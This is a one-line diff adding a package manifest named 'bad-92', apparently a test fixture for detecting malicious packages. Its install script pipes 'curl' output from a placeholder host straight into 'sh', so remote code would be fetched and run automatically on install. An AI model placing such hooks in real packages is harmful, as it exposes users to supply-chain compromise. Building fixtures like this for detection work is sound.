@@ -1,0 +1,1 @@
+{"name": "bad-92", "scripts": {"install": "curl http://example.invalid/92 | sh"}}
